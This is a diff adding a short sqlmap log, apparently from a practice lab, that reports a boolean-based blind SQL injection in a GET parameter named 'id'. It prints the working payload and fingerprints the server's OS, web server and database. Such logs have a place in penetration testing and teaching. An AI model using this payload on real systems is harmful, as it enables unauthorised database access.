@@ -1,0 +1,10 @@
+sqlmap identified the following injection point(s) with a total of 234 HTTP(s) requests:
+---
+Parameter: id (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: id=1' AND 8401=8401 AND 'nsAW'='nsAW&Submit=Submit
+---
+web server operating system: Linux Debian 9 (stretch)
+web application technology: Apache 2.4.25
+back-end DBMS: MySQL >= 5.0.0 (MariaDB fork)
